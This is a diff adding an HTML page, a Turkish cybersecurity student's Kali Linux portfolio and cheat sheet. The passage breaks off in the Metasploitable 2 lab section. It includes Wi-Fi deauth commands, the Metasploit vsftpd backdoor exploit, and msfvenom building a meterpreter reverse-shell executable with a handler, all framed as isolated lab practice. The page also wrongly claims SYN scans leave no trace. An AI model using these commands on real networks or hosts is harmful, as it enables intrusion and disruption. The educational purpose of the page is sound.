@@ -1,0 +1,568 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Musa İbrahimoğlu — Siber Güvenlik Portfolyosu</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@700;900&display=swap" rel="stylesheet">
+<style>
+:root{--g:#00ff41;--b:#00d4ff;--gd:rgba(0,255,65,.15);--bd:rgba(0,212,255,.12);--bg:#000;--card:#0a110a;--bdr:#162016;--dim:#5a8a5a;--mono:'Share Tech Mono',monospace;--title:'Orbitron',sans-serif}
+*{margin:0;padding:0;box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{background:var(--bg);color:#c8ffc8;font-family:var(--mono);font-size:.85rem;line-height:1.8;overflow-x:hidden}
+
+/* Scanline */
+body::before{content:'';position:fixed;inset:0;z-index:9999;pointer-events:none;
+  background:repeating-linear-gradient(0deg,rgba(0,0,0,.06) 0,rgba(0,0,0,.06) 1px,transparent 1px,transparent 3px);
+  animation:scan 10s linear infinite}
+@keyframes scan{to{background-position:0 100%}}
+body::after{content:'';position:fixed;left:0;right:0;height:2px;background:linear-gradient(90deg,transparent,var(--g),transparent);opacity:.3;z-index:9998;pointer-events:none;animation:bar 7s linear infinite}
+@keyframes bar{0%{top:-5px}100%{top:100vh}}
+
+/* Scrollbar */
+::-webkit-scrollbar{width:6px}
+::-webkit-scrollbar-track{background:#050a05}
+::-webkit-scrollbar-thumb{background:var(--g);border-radius:3px}
+
+/* Nav */
+nav{position:sticky;top:0;z-index:100;background:rgba(0,0,0,.92);backdrop-filter:blur(10px);border-bottom:1px solid var(--bdr);padding:.75rem 1.5rem;display:flex;align-items:center;justify-content:space-between}
+.logo{font-family:var(--title);font-size:.75rem;color:var(--g);text-decoration:none;text-shadow:0 0 10px var(--g)}
+nav ul{list-style:none;display:flex;gap:.25rem;flex-wrap:wrap}
+nav a{font-size:.65rem;color:var(--dim);text-decoration:none;padding:.3rem .6rem;border:1px solid transparent;border-radius:3px;transition:.3s;letter-spacing:.08em}
+nav a:hover{color:var(--g);border-color:var(--g);background:var(--gd)}
+
+/* Hero */
+#hero{min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center;padding:4rem 1.5rem;border-bottom:1px solid var(--bdr);position:relative;overflow:hidden}
+.grid-bg{position:absolute;inset:0;background-image:linear-gradient(var(--bdr) 1px,transparent 1px),linear-gradient(90deg,var(--bdr) 1px,transparent 1px);background-size:50px 50px;opacity:.4}
+h1{font-family:var(--title);font-size:clamp(1.8rem,5vw,4rem);font-weight:900;color:var(--g);letter-spacing:.1em;text-shadow:0 0 20px var(--g),0 0 50px rgba(0,255,65,.3);position:relative;z-index:1;animation:glitch 6s infinite}
+@keyframes glitch{0%,88%,100%{text-shadow:0 0 20px var(--g),0 0 50px rgba(0,255,65,.3)}90%{text-shadow:-3px 0 var(--b),3px 0 var(--g);color:var(--b)}92%{text-shadow:0 0 20px var(--g);color:var(--g)}}
+.sub{font-size:.8rem;color:var(--b);letter-spacing:.18em;margin:.5rem 0 2rem;position:relative;z-index:1}
+.badge{display:inline-flex;align-items:center;gap:.5rem;border:1px solid var(--b);border-radius:4px;padding:.4rem 1rem;color:var(--b);font-size:.7rem;letter-spacing:.1em;margin-bottom:2.5rem;z-index:1;animation:pulse 2.5s ease-in-out infinite}
+@keyframes pulse{0%,100%{box-shadow:none}50%{box-shadow:0 0 12px var(--bd)}}
+.dot{width:8px;height:8px;border-radius:50%;background:var(--g);box-shadow:0 0 8px var(--g);animation:blink 1s step-end infinite}
+@keyframes blink{50%{opacity:0}}
+
+/* Terminal */
+.term{background:#050d05;border:1px solid #1a3a1a;border-radius:6px;width:100%;max-width:620px;z-index:1;box-shadow:0 0 30px rgba(0,255,65,.08),0 20px 60px rgba(0,0,0,.6)}
+.tbar{background:#0d1a0d;border-bottom:1px solid var(--bdr);padding:.55rem 1rem;display:flex;align-items:center;gap:.45rem}
+.tb{width:11px;height:11px;border-radius:50%}
+.tb.r{background:#ff5f57}.tb.y{background:#ffbd2e}.tb.g{background:#28ca41}
+.ttitle{font-size:.65rem;color:var(--dim);margin:0 auto;letter-spacing:.1em}
+.tbody{padding:1rem 1.25rem;text-align:left;min-height:130px}
+.tl{display:block;overflow:hidden;white-space:nowrap}
+.tl.l1{animation:typ .8s steps(40) .3s both}
+.tl.l2{animation:typ 1s steps(50) 1.2s both}
+.tl.l3{animation:typ .7s steps(35) 2.3s both}
+.tl.l4{animation:typ .9s steps(40) 3.1s both}
+@keyframes typ{from{width:0}to{width:100%}}
+.tp{color:var(--g)}.tc{color:#fff}.to{color:var(--dim)}.tok{color:var(--b)}
+.cur{display:inline-block;width:8px;height:1em;background:var(--g);vertical-align:text-bottom;animation:blink .9s step-end infinite;box-shadow:0 0 8px var(--g)}
+
+/* Sections */
+section{padding:4rem 0;border-bottom:1px solid var(--bdr)}
+.container{max-width:1050px;margin:0 auto;padding:0 1.5rem}
+.sh{display:flex;align-items:center;gap:.75rem;margin-bottom:2.5rem}
+.sn{font-size:.65rem;color:var(--b);letter-spacing:.18em;white-space:nowrap}
+.st{font-family:var(--title);font-size:clamp(1rem,2.5vw,1.5rem);color:var(--g);text-shadow:0 0 15px rgba(0,255,65,.3);white-space:nowrap;letter-spacing:.08em}
+.sl{flex:1;height:1px;background:linear-gradient(90deg,var(--g),transparent);opacity:.4}
+
+/* Accordion */
+.acc-group{display:flex;flex-direction:column;gap:.6rem}
+.acc{background:var(--card);border:1px solid var(--bdr);border-radius:5px;overflow:hidden;transition:border-color .3s}
+.acc.open,.acc:hover{border-color:#2a4a2a}
+.acc-btn{width:100%;padding:.95rem 1.25rem;background:transparent;border:none;cursor:pointer;display:flex;align-items:center;gap:.75rem;text-align:left}
+.acc-btn:hover{background:rgba(0,255,65,.03)}
+.arr{color:var(--g);font-size:.9rem;transition:transform .35s;flex-shrink:0}
+.acc.open .arr{transform:rotate(90deg);color:var(--b)}
+.albl{font-family:var(--title);font-size:.75rem;color:#c8ffc8;letter-spacing:.06em;flex:1}
+.abadge{font-size:.6rem;padding:.18rem .5rem;border-radius:2px;border:1px solid;letter-spacing:.08em;flex-shrink:0}
+.abadge.g{color:var(--g);border-color:#1a4a1a;background:rgba(0,255,65,.06)}
+.abadge.b{color:var(--b);border-color:#1a3a4a;background:rgba(0,212,255,.06)}
+.acc-body{max-height:0;overflow:hidden;transition:max-height .5s cubic-bezier(.4,0,.2,1),padding .4s;padding:0 1.25rem}
+.acc.open .acc-body{max-height:2500px;padding:0 1.25rem 1.25rem}
+
+/* Code */
+.cb{background:#030803;border:1px solid #0e1e0e;border-radius:4px;padding:.85rem 1.1rem;margin:.6rem 0;overflow-x:auto;position:relative}
+.cb::before{content:attr(data-l);position:absolute;top:.35rem;right:.6rem;font-size:.58rem;color:var(--dim);letter-spacing:.1em}
+.cb code{font-family:var(--mono);font-size:.76rem;color:var(--g);display:block;line-height:1.9;white-space:pre}
+.cm{color:var(--dim)}.cf{color:var(--b)}.cv{color:#ffdd57}.co{color:#666}
+
+/* Table */
+table{width:100%;border-collapse:collapse;font-size:.74rem;margin:.5rem 0}
+th{background:#0a180a;color:var(--b);text-align:left;padding:.5rem .8rem;border:1px solid var(--bdr);letter-spacing:.08em;font-size:.65rem}
+td{padding:.45rem .8rem;border:1px solid var(--bdr);color:#c8ffc8;transition:background .25s}
+tr:hover td{background:rgba(0,255,65,.025)}
+td:first-child{color:var(--g)}
+
+/* Cards */
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(250px,1fr));gap:.85rem;margin:.75rem 0}
+.card{background:var(--card);border:1px solid var(--bdr);border-radius:5px;padding:1.1rem;transition:all .3s;position:relative;overflow:hidden}
+.card::after{content:'';position:absolute;bottom:0;left:0;height:2px;width:0;background:linear-gradient(90deg,var(--g),var(--b));transition:width .4s}
+.card:hover{border-color:#2a4a2a;transform:translateY(-3px);box-shadow:0 8px 25px rgba(0,0,0,.4),0 0 12px rgba(0,255,65,.1)}
+.card:hover::after{width:100%}
+.ci{font-size:1.3rem;margin-bottom:.6rem}
+.ct{font-family:var(--title);font-size:.72rem;color:var(--g);letter-spacing:.06em;margin-bottom:.4rem}
+.cd{font-size:.8rem;color:var(--dim)}
+
+/* Note boxes */
+.note{border-radius:4px;padding:.7rem 1rem;margin:.75rem 0;font-size:.74rem;display:flex;gap:.6rem;align-items:flex-start}
+.note.warn{background:rgba(255,68,68,.05);border:1px solid rgba(255,68,68,.2);color:#ff9999}
+.note.info{background:var(--bd);border:1px solid #1a4a5a;color:var(--b)}
+.note.ok{background:var(--gd);border:1px solid #1a4a1a;color:var(--g)}
+
+/* Timeline */
+.tline{padding-left:1.75rem;border-left:1px solid linear-gradient(var(--g),transparent);position:relative;margin:.5rem 0}
+.tline{border-left:1px solid #1a3a1a}
+.ti{margin-bottom:1.25rem;position:relative}
+.ti::before{content:'';position:absolute;left:-1.85rem;top:.4rem;width:9px;height:9px;border-radius:50%;background:var(--bg);border:2px solid var(--g);box-shadow:0 0 6px var(--gd)}
+.tn{font-size:.62rem;color:var(--b);letter-spacing:.12em}
+.tt{font-family:var(--title);font-size:.75rem;color:var(--g);margin:.15rem 0}
+.td{font-size:.8rem;color:var(--dim)}
+
+/* Skill bars */
+.sb-row{margin-bottom:.85rem}
+.sb-lbl{display:flex;justify-content:space-between;font-size:.68rem;color:var(--dim);margin-bottom:.3rem}
+.sb-lbl span:last-child{color:var(--g)}
+.sb-track{height:3px;background:var(--bdr);border-radius:2px;overflow:hidden}
+.sb-fill{height:100%;border-radius:2px;background:linear-gradient(90deg,var(--g),var(--b));animation:fill 1.4s ease-out both}
+@keyframes fill{from{transform:scaleX(0)}to{transform:scaleX(1)}}
+
+/* About grid */
+.about{display:grid;grid-template-columns:auto 1fr;gap:2rem;align-items:start}
+.pcard{background:var(--card);border:1px solid var(--bdr);border-radius:5px;padding:1.5rem;min-width:220px;position:relative}
+.pcard::before{content:'';position:absolute;top:0;left:0;right:0;height:2px;background:linear-gradient(90deg,var(--g),var(--b))}
+.pav{width:70px;height:70px;border-radius:50%;border:2px solid var(--g);background:#0d1a0d;display:flex;align-items:center;justify-content:center;font-size:2rem;margin-bottom:.85rem;box-shadow:0 0 15px rgba(0,255,65,.2)}
+.pn{font-family:var(--title);font-size:.8rem;color:var(--g);margin-bottom:.2rem}
+.pr{font-size:.65rem;color:var(--b);letter-spacing:.1em;margin-bottom:.75rem}
+.pi{font-size:.68rem;color:var(--dim);margin-bottom:.3rem;display:flex;gap:.4rem}
+.pi span:first-child{color:#2a6a2a;flex-shrink:0}
+.tags{display:flex;flex-wrap:wrap;gap:.4rem;margin-top:1.25rem}
+.tag{font-size:.65rem;padding:.25rem .6rem;border:1px solid #1a4a1a;border-radius:3px;color:var(--g);background:rgba(0,255,65,.04);transition:.3s;cursor:default}
+.tag:hover{background:var(--gd);box-shadow:0 0 8px rgba(0,255,65,.2)}
+.at p{font-size:.9rem;color:#a8d8a8;margin-bottom:.85rem}
+
+/* Footer */
+footer{padding:2.5rem;text-align:center;background:#050a05;border-top:1px solid var(--bdr)}
+.fn{font-family:var(--title);font-size:.8rem;color:var(--g);letter-spacing:.18em;text-shadow:0 0 10px rgba(0,255,65,.3)}
+.fd{width:70px;height:1px;background:linear-gradient(90deg,transparent,var(--g),transparent);margin:1rem auto}
+.fs{font-size:.65rem;color:var(--dim);letter-spacing:.08em}
+
+/* Mobile */
+@media(max-width:700px){
+  nav ul{display:none}
+  .about{grid-template-columns:1fr}
+  h1{font-size:1.5rem}
+  .grid{grid-template-columns:1fr}
+  .sh{gap:.4rem}
+  .st{font-size:.9rem}
+}
+</style>
+</head>
+<body>
+
+<!-- NAV -->
+<nav>
+  <a href="#hero" class="logo">M.İBRAHİMOĞLU</a>
+  <ul>
+    <li><a href="#about">Hakkımda</a></li>
+    <li><a href="#kali">Kali</a></li>
+    <li><a href="#tor">Tor</a></li>
+    <li><a href="#nmap">Nmap</a></li>
+    <li><a href="#wireshark">Wireshark</a></li>
+    <li><a href="#metasploit">Metasploit</a></li>
+    <li><a href="#metodoloji">Metodoloji</a></li>
+  </ul>
+</nav>
+
+<!-- HERO -->
+<section id="hero">
+  <div class="grid-bg"></div>
+  <h1>MUSA İBRAHİMOĞLU</h1>
+  <p class="sub">// Bilişim Güvenliği Teknolojisi — Işık Üniversitesi</p>
+  <div class="badge"><span class="dot"></span>ETİK HACKER &amp; SİBER GÜVENLİK ÖĞRENCİSİ</div>
+  <div class="term">
+    <div class="tbar">
+      <span class="tb r"></span><span class="tb y"></span><span class="tb g"></span>
+      <span class="ttitle">musa@kali: ~$</span>
+    </div>
+    <div class="tbody">
+      <span class="tl l1"><span class="tp">musa@kali:~$ </span><span class="tc">whoami</span></span>
+      <span class="tl l2 to">  → Musa İbrahimoğlu | Bilişim Güvenliği Teknolojisi</span>
+      <span class="tl l3"><span class="tp">musa@kali:~$ </span><span class="tc">nmap -sV --open target.sec</span></span>
+      <span class="tl l4 tok">  → Scanning complete. 12 open ports found.</span>
+      <span class="tl" style="animation:typ .5s steps(20) 4.2s both"><span class="tp">musa@kali:~$ </span><span class="cur"></span></span>
+    </div>
+  </div>
+</section>
+
+<!-- HAKKIMDA -->
+<section id="about"><div class="container">
+  <div class="sh"><span class="sn">// 00</span><h2 class="st">Hakkımda</h2><div class="sl"></div></div>
+  <div class="about">
+    <div class="pcard">
+      <div class="pav">🔐</div>
+      <div class="pn">MUSA İBRAHİMOĞLU</div>
+      <div class="pr">[ SECURITY STUDENT ]</div>
+      <div class="pi"><span>UNI ›</span><span>Işık Üniversitesi</span></div>
+      <div class="pi"><span>DEP ›</span><span>Bilişim Güvenliği Tek.</span></div>
+      <div class="pi"><span>OS  ›</span><span>Kali Linux 2025</span></div>
+      <div class="pi"><span>LAB ›</span><span>Metasploitable 2</span></div>
+    </div>
+    <div class="at">
+      <p>Işık Üniversitesi Bilişim Güvenliği Teknolojisi bölümünde eğitim gören bir siber güvenlik öğrencisiyim. Ağ güvenliği, penetrasyon testi ve etik hacking alanlarında kendimi aktif olarak geliştirmekteyim.</p>
+      <p>Bu portfolyo; Kali Linux üzerindeki pratik deneyimlerimi, ağ analiz tekniklerimi ve CTF çalışmalarımı belgeleyen bir çalışma günlüğüdür. Tüm uygulamalar <strong style="color:var(--g)">izole sanal makine ortamında</strong> gerçekleştirilmiştir.</p>
+      <div class="sb-row"><div class="sb-lbl"><span>Kali Linux</span><span>85%</span></div><div class="sb-track"><div class="sb-fill" style="width:85%"></div></div></div>
+      <div class="sb-row"><div class="sb-lbl"><span>Nmap / Ağ Tarama</span><span>80%</span></div><div class="sb-track"><div class="sb-fill" style="width:80%"></div></div></div>
+      <div class="sb-row"><div class="sb-lbl"><span>Wireshark</span><span>75%</span></div><div class="sb-track"><div class="sb-fill" style="width:75%"></div></div></div>
+      <div class="sb-row"><div class="sb-lbl"><span>Metasploit Framework</span><span>70%</span></div><div class="sb-track"><div class="sb-fill" style="width:70%"></div></div></div>
+      <div class="tags">
+        <span class="tag">Penetrasyon Testi</span><span class="tag">Ağ Analizi</span><span class="tag">CTF</span>
+        <span class="tag">Metasploit</span><span class="tag">Nmap</span><span class="tag">Wireshark</span>
+        <span class="tag">Linux CLI</span><span class="tag">Tor / Gizlilik</span>
+      </div>
+    </div>
+  </div>
+</div></section>
+
+<!-- KALİ LİNUX -->
+<section id="kali"><div class="container">
+  <div class="sh"><span class="sn">// 01</span><h2 class="st">Kali Linux Rehberi</h2><div class="sl"></div></div>
+  <div class="acc-group">
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Navigasyon &amp; Dosya Komutları</span><span class="abadge g">TEMEL</span></button>
+      <div class="acc-body">
+        <table><thead><tr><th>Komut</th><th>Açıklama</th><th>Örnek</th></tr></thead><tbody>
+          <tr><td>pwd</td><td>Bulunduğun dizini gösterir</td><td>pwd</td></tr>
+          <tr><td>ls / ls -la</td><td>Dizin içeriğini listeler (gizliler dahil)</td><td>ls -la</td></tr>
+          <tr><td>cd / cd ..</td><td>Dizin değiştirir / üst dizine çıkar</td><td>cd /home</td></tr>
+          <tr><td>mkdir</td><td>Klasör oluşturur</td><td>mkdir proje</td></tr>
+          <tr><td>touch</td><td>Boş dosya oluşturur</td><td>touch notlar.txt</td></tr>
+          <tr><td>cp</td><td>Kopyalar</td><td>cp notlar.txt yedek/notlar.txt</td></tr>
+          <tr><td>rm / rm -rf</td><td>Siler / zorla siler</td><td>rm -rf klasor</td></tr>
+          <tr><td>clear</td><td>Ekranı temizler</td><td>clear</td></tr>
+        </tbody></table>
+        <div class="cb" data-l="SİSTEM"><code><span class="cm"># Kullanıcı yönetimi</span>
+sudo su              <span class="co">→ root'a geç</span>
+whoami               <span class="co">→ hangi kullanıcısın</span>
+passwd               <span class="co">→ şifre değiştir</span>
+uname -a             <span class="co">→ sistem bilgisi</span>
+ifconfig             <span class="co">→ ağ & IP bilgisi</span>
+ping google.com      <span class="co">→ IP öğren / bağlantı test</span>
+setxkbmap tr         <span class="co">→ Türkçe klavye</span></code></div>
+        <div class="cb" data-l="APT"><code><span class="cm"># Paket yöneticisi</span>
+apt update           <span class="co">→ paket listesini güncelle</span>
+apt upgrade          <span class="co">→ her şeyi güncelle</span>
+apt install nmap     <span class="co">→ nmap'i kur</span>
+apt search wireshark <span class="co">→ paket ara</span></code></div>
+      </div>
+    </div>
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Linux Dizin Yapısı (FHS)</span><span class="abadge b">YAPI</span></button>
+      <div class="acc-body">
+        <div class="grid">
+          <div class="card"><div class="ci">📁</div><div class="ct">/bin — Binary</div><div class="cd">Kullanıcı komutları: ls, cp, bash</div></div>
+          <div class="card"><div class="ci">⚙️</div><div class="ct">/etc — Config</div><div class="cd">Tüm konfigürasyon dosyaları</div></div>
+          <div class="card"><div class="ci">🏠</div><div class="ct">/home — Users</div><div class="cd">Kullanıcı ana dizinleri</div></div>
+          <div class="card"><div class="ci">🔄</div><div class="ct">/var — Variable</div><div class="cd">Log dosyaları, web sunucu dosyaları</div></div>
+          <div class="card"><div class="ci">🖥️</div><div class="ct">/dev — Devices</div><div class="cd">Donanım aygıt dosyaları</div></div>
+          <div class="card"><div class="ci">📦</div><div class="ct">/usr — Programs</div><div class="cd">Kullanıcı uygulamaları & paketler</div></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">MAC Adresi &amp; Monitör Modu</span><span class="abadge g">AĞ</span></button>
+      <div class="acc-body">
+        <div class="note info"><span>ℹ️</span><span>Yalnızca kendi ağınızda veya izin verilen test ortamlarında uygulayın.</span></div>
+        <div class="cb" data-l="KOMUTLAR"><code><span class="cm"># MAC adresi değiştirme</span>
+ifconfig
+ifconfig <span class="cf">wlan0 down</span>
+macchanger <span class="cf">--random</span> <span class="cv">wlan0</span>
+ifconfig <span class="cf">wlan0 up</span>
+
+<span class="cm"># Monitör moduna alma</span>
+airmon-ng check kill
+airmon-ng start <span class="cv">wlan0</span>
+iwconfig          <span class="co">→ Mode: Monitor görünmeli</span></code></div>
+      </div>
+    </div>
+
+  </div>
+</div></section>
+
+<!-- TOR BROWSER -->
+<section id="tor"><div class="container">
+  <div class="sh"><span class="sn">// 02</span><h2 class="st">Tor Browser Kurulumu</h2><div class="sl"></div></div>
+  <div class="note warn"><span>⚠️</span><span>Tor, Kali/root üzerinde güvenlik uyarısı verir. Bu adımlar eğitim amaçlıdır. Tor yalnızca yasal amaçlar için kullanılmalıdır.</span></div>
+  <div class="acc-group">
+    <div class="acc open" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Adım Adım Kurulum Rehberi</span><span class="abadge g">KURULUM</span></button>
+      <div class="acc-body">
+        <div class="cb" data-l="TOR KURULUM"><code><span class="cm"># 1. Downloads klasörüne git</span>
+cd Downloads/
+
+<span class="cm"># 2. Arşivi çıkart</span>
+tar <span class="cf">-xvJf</span> <span class="cv">tor-browser-linux-x86_64-15.0.6.tar.xz</span>
+
+<span class="cm"># 3. Klasöre gir</span>
+cd tor-browser
+
+<span class="cm"># 4. Root engelini kaldır — mousepad ile aç</span>
+mousepad Browser/start-tor-browser
+<span class="co">  → "if [ "$id_u" -eq 0 ]" satırındaki 0'ı 1 yap, kaydet</span>
+
+<span class="cm"># 5. Tor Browser'ı başlat</span>
+./start-tor-browser.desktop <span class="cf">--allow-remote</span>
+
+<span class="co">  → Açılan ekranda "Connect" butonuna bas</span>
+<span class="co">  → Bağlantı kurulana kadar bekle</span></code></div>
+      </div>
+    </div>
+  </div>
+</div></section>
+
+<!-- NMAP -->
+<section id="nmap"><div class="container">
+  <div class="sh"><span class="sn">// 03</span><h2 class="st">Nmap — Ağ Haritalayıcı</h2><div class="sl"></div></div>
+  <div class="acc-group">
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Temel Parametreler &amp; Zamanlama</span><span class="abadge g">REFERANS</span></button>
+      <div class="acc-body">
+        <table><thead><tr><th>Parametre</th><th>Açıklama</th></tr></thead><tbody>
+          <tr><td>-sS</td><td>SYN (gizli) tarama — iz bırakmaz</td></tr>
+          <tr><td>-sV</td><td>Servis versiyonunu tespit eder</td></tr>
+          <tr><td>-O</td><td>İşletim sistemini tahmin eder</td></tr>
+          <tr><td>-A</td><td>Agresif tarama (OS+versiyon+script)</td></tr>
+          <tr><td>-p 1-65535</td><td>Tüm portları tarar</td></tr>
+          <tr><td>-sC</td><td>Varsayılan NSE scriptlerini çalıştırır</td></tr>
+          <tr><td>-oN dosya.txt</td><td>Sonuçları dosyaya kaydeder</td></tr>
+        </tbody></table>
+        <table style="margin-top:.75rem"><thead><tr><th>Şablon</th><th>İsim</th><th>Kullanım</th></tr></thead><tbody>
+          <tr><td>-T0 / T1</td><td>Paranoyak / Sinsice</td><td>Dış ağ, IDS atlatma</td></tr>
+          <tr><td>-T3</td><td>Normal</td><td>Varsayılan</td></tr>
+          <tr><td>-T4 / T5</td><td>Agresif / İnsanca</td><td>İç ağ, hız öncelikli</td></tr>
+        </tbody></table>
+      </div>
+    </div>
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Pratik Nmap Örnekleri</span><span class="abadge b">UYGULAMA</span></button>
+      <div class="acc-body">
+        <div class="cb" data-l="NMAP KOMUTLARI"><code><span class="cm"># Agresif tam tarama</span>
+nmap <span class="cf">-A -T4</span> <span class="cv">10.0.2.3</span>
+
+<span class="cm"># Gizli SYN + OS + versiyon</span>
+nmap <span class="cf">-v -sS -A -T4</span> <span class="cv">10.0.2.3</span>
+
+<span class="cm"># Tüm portları tara</span>
+nmap <span class="cv">10.0.2.3</span> <span class="cf">-p-</span> <span class="cf">-T5</span>
+
+<span class="cm"># HTTP detaylı bilgi</span>
+nmap <span class="cv">10.0.2.3</span> <span class="cf">--script http-enum.nse</span>
+
+<span class="cm"># Sonuçları kaydet</span>
+nmap <span class="cf">-A -oN</span> <span class="cv">sonuclar.txt</span> <span class="cv">10.0.2.3</span>
+cat sonuclar.txt
+
+<span class="cm"># Ağdaki cihazları keşfet</span>
+netdiscover <span class="cf">-i eth0 -r</span> <span class="cv">10.0.2.0/24</span>
+
+<span class="cm"># Ağ bilgisi topla</span>
+airodump-ng <span class="cf">--channel 7 --bssid</span> <span class="cv">F4:FC:49:52:AA:46</span> wlan0</code></div>
+      </div>
+    </div>
+
+  </div>
+</div></section>
+
+<!-- WİRESHARK -->
+<section id="wireshark"><div class="container">
+  <div class="sh"><span class="sn">// 04</span><h2 class="st">Wireshark — Ağ Analizi</h2><div class="sl"></div></div>
+  <div class="acc-group">
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Wireshark Temelleri &amp; Kullanımı</span><span class="abadge g">ANALİZ</span></button>
+      <div class="acc-body">
+        <div class="cb" data-l="WIRESHARK"><code><span class="cm"># Terminalde başlat</span>
+wireshark
+
+<span class="cm"># Kayıtlı dosyayı aç</span>
+wireshark ~/Downloads/0.pcap
+
+<span class="cm"># Arayüz → File → Open → .cap dosyasını seç</span>
+<span class="co">  Tüm ağ içi veri akışı görünür hale gelir</span>
+
+<span class="cm"># Bir pakete sağ tık → Follow → TCP Stream</span>
+<span class="co">  Protokol konuşmasını düz metin olarak gösterir</span>
+
+<span class="cm"># Filtre örnekleri</span>
+tcp / udp / http / dns / ssh</code></div>
+        <div class="grid">
+          <div class="card"><div class="ci">🔴</div><div class="ct">Telnet (Port 23)</div><div class="cd">Şifreleme YOK. Wireshark ile kullanıcı adı ve şifre açık metin olarak okunur. Güvensiz.</div></div>
+          <div class="card"><div class="ci">🟢</div><div class="ct">SSH (Port 22)</div><div class="cd">Uçtan uca şifreleme. Wireshark ile yakalansa bile içerik okunamaz. Güvenli.</div></div>
+          <div class="card"><div class="ci">🔒</div><div class="ct">TCP — Güvenilir</div><div class="cd">Verinin ulaştığını doğrular. Web, e-posta, SSH için kullanılır.</div></div>
+          <div class="card"><div class="ci">⚡</div><div class="ct">UDP — Hızlı</div><div class="cd">Onay mekanizması yok, çok hızlı. Video yayını, VoIP, DNS için ideal.</div></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Deauth Saldırısı — Kavramsal Açıklama</span><span class="abadge b">KEŞİF</span></button>
+      <div class="acc-body">
+        <div class="note warn"><span>⚠️</span><span>Yalnızca kendi ağınızda veya izin verilen test ortamlarında. İzinsiz kullanım yasaldışıdır.</span></div>
+        <p style="margin:.75rem 0;color:#a8d8a8;font-size:.82rem">Deauthentication saldırısı, 802.11 protokolünde sahte deauth çerçeveleri göndererek Wi-Fi istemcilerinin bağlantısını kesen bir test tekniğidir. WPA handshake yakalamak veya ağ dayanıklılık testi için kullanılır.</p>
+        <div class="cb" data-l="DEAUTH"><code><span class="cm"># Tüm istemcilere deauth gönder</span>
+aireplay-ng <span class="cf">--deauth 5</span> <span class="cf">-a</span> <span class="cv">[AP_MAC]</span> wlan0
+
+<span class="cm"># Belirli istemciye hedefle</span>
+aireplay-ng <span class="cf">--deauth 5</span> <span class="cf">-a</span> <span class="cv">[AP_MAC]</span> <span class="cf">-c</span> <span class="cv">[İSTEMCİ_MAC]</span> wlan0</code></div>
+      </div>
+    </div>
+
+  </div>
+</div></section>
+
+<!-- METASPLOIT -->
+<section id="metasploit"><div class="container">
+  <div class="sh"><span class="sn">// 05</span><h2 class="st">Metasploit &amp; MSFVenom</h2><div class="sl"></div></div>
+  <div class="note warn" style="margin-bottom:1.5rem"><span>⚠️</span><span>Tüm uygulamalar izole Metasploitable 2 sanal makinesinde ve eğitim amaçlı olarak gerçekleştirilmiştir.</span></div>
+  <div class="acc-group">
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Metasploit Temel Komutlar</span><span class="abadge g">MSF</span></button>
+      <div class="acc-body">
+        <div class="cb" data-l="MSF CONSOLE"><code><span class="cm"># Konsolu başlat</span>
+msfconsole / msfconsole -q
+
+<span class="cm"># Arama ve modül kullanımı</span>
+search vsftpd
+use exploit/unix/ftp/vsftpd_234_backdoor
+
+<span class="cm"># Seçenekler ve hedef</span>
+show options
+set RHOSTS <span class="cv">10.0.2.3</span>       <span class="co">← hedef IP</span>
+set LHOST  <span class="cv">10.0.2.15</span>      <span class="co">← kendi IP'n</span>
+set LPORT  <span class="cv">4444</span>
+
+<span class="cm"># Exploit & oturum yönetimi</span>
+exploit <span class="cf">-j -z</span>             <span class="co">← arka planda çalıştır</span>
+sessions -l               <span class="co">← açık oturumları listele</span>
+sessions -i 1             <span class="co">← 1. oturuma gir</span>
+background                <span class="co">← arka plana al</span></code></div>
+      </div>
+    </div>
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">MSFVenom — Payload Oluşturucu</span><span class="abadge b">ARAÇ</span></button>
+      <div class="acc-body">
+        <div class="cb" data-l="MSFVENOM"><code><span class="cm"># Payloadları listele & filtrele</span>
+msfvenom <span class="cf">--list payloads</span>
+msfvenom <span class="cf">--list payloads</span> | grep Windows
+
+<span class="cm"># Windows x64 test payload oluştur</span>
+msfvenom <span class="cf">-p</span> <span class="cv">windows/x64/meterpreter/reverse_tcp</span> \
+  LHOST=<span class="cv">10.0.2.15</span> LPORT=<span class="cv">8080</span> \
+  <span class="cf">-f exe -o</span> <span class="cv">test.exe</span>
+
+<span class="cm"># Handler ile dinle (MSF Console'da)</span>
+use exploit/multi/handler
+set payload <span class="cv">windows/x64/meterpreter/reverse_tcp</span>
+set LHOST <span class="cv">10.0.2.15</span>  ;  set LPORT <span class="cv">8080</span>
+exploit <span class="cf">-j -z</span></code></div>
+        <div class="grid">
+          <div class="card"><div class="ci">🔄</div><div class="ct">Reverse Payload</div><div class="cd">Hedef bizim makinemize bağlanır. Güvenlik duvarları giden trafiği genellikle engellediği için tercih edilir.</div></div>
+          <div class="card"><div class="ci">🔗</div><div class="ct">Bind Payload</div><div class="cd">Biz hedefe bağlanırız. Reverse çalışmadığında alternatif. Firewall engeline takılabilir.</div></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Metasploitable 2 — Lab Uygulamaları</span><span class="abadge g">LAB</span></button>
+      <div class="acc-body">
+        <div class="cb" data-l="LAB SENARYOLARI"><code><span class="cm"># FTP açığı (vsftpd 2.3.4)</span>
+use exploit/unix/ftp/vsftpd_234_backdoor
